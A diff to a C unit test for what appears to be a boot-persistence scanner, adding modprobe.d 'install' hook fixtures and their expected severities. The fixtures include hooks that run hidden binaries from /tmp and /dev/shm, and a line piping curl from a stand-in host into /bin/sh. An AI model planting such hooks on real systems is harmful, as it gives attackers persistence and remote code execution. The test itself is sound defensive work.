@@ -181,11 +181,20 @@ static void test_modprobe_install_hook(void) {
     make_root();
     write_file("/etc/modprobe.d/blacklist.conf",
                "install usb-storage /bin/true\n"
+               "install firewire-ohci :\n"
+               "install cramfs false\n"
                "install snd-pcm /sbin/modprobe --ignore-install snd-pcm && /sbin/modprobe snd-pcm-oss\n"
                "# install x /tmp/commented\n"
                "options snd-hda-intel model=auto\n");
+    // Stock Fedora/Ubuntu ndctl hook: a system binary, so MEDIUM, not a rootkit.
+    write_file("/usr/lib/modprobe.d/nvdimm-security.conf",
+               "install libnvdimm /usr/bin/ndctl load-keys ; /sbin/modprobe --ignore-install libnvdimm $CMDLINE_OPTS\n");
     write_file("/usr/lib/modprobe.d/evil.conf", "install e1000e /usr/bin/kworkerd --ignore-install\n");
     write_file("/etc/modprobe.d/chain.conf", "install loop /sbin/modprobe --ignore-install loop; /dev/shm/.x\n");
+    write_file("/etc/modprobe.d/tmp.conf", "install ext4 /tmp/.evil\n");
+    write_file("/etc/modprobe.d/local.conf", "install xfs /usr/local/bin/hook\n");
+    write_file("/etc/modprobe.d/up.conf", "install vfat /usr/bin/../../opt/x\n");
+    write_file("/etc/modprobe.d/fetch.conf", "install nfs /usr/bin/curl -s http://x/a | /bin/sh\n");
     write_file("/etc/modprobe.d/notconf.txt", "install foo /usr/bin/evil\n");
 
     preload_scan_result_t res;
@@ -193,12 +202,20 @@ static void test_modprobe_install_hook(void) {
     remove_tree();
 
     ASSERT_INT_EQ(err, BOOTO_OK, "Scan must return BOOTO_OK");
-    ASSERT_INT_EQ(res.threats_detected, 2, "Only the foreign command and the temp-path chain are hooks");
-    for (int i = 0; i < res.threats_detected; i++) {
-        ASSERT_STR_EQ(res.findings[i].rule_id, "PERSIST_MODPROBE_INSTALL", "Rule ID");
-        bool known = strcmp(res.findings[i].target_library, "/usr/bin/kworkerd") == 0 ||
-                     strcmp(res.findings[i].target_library, "/sbin/modprobe") == 0;
-        ASSERT_TRUE(known, "Target is the program the hook runs");
+    static const struct { const char *target; booto_severity_t sev; } want[] = {
+        { "/usr/bin/ndctl", SEVERITY_MEDIUM },        { "/usr/bin/kworkerd", SEVERITY_MEDIUM },
+        { "/sbin/modprobe", SEVERITY_CRITICAL },      { "/tmp/.evil", SEVERITY_CRITICAL },
+        { "/usr/local/bin/hook", SEVERITY_CRITICAL }, { "/usr/bin/../../opt/x", SEVERITY_CRITICAL },
+        { "/usr/bin/curl", SEVERITY_CRITICAL },
+    };
+    ASSERT_INT_EQ(res.threats_detected, 7, "Blacklists and modprobe chains are silent; every other hook is reported");
+    for (size_t w = 0; w < sizeof(want) / sizeof(want[0]); w++) {
+        bool found = false;
+        for (int i = 0; i < res.threats_detected; i++)
+            found |= strcmp(res.findings[i].rule_id, "PERSIST_MODPROBE_INSTALL") == 0 &&
+                     strcmp(res.findings[i].target_library, want[w].target) == 0 && res.findings[i].severity == want[w].sev;
+        if (!found) printf("missing %s\n", want[w].target);
+        ASSERT_TRUE(found, "System binaries MEDIUM; temp, hidden, local or fetched CRITICAL");
     }
     TEST_PASS("test_modprobe_install_hook");
 }
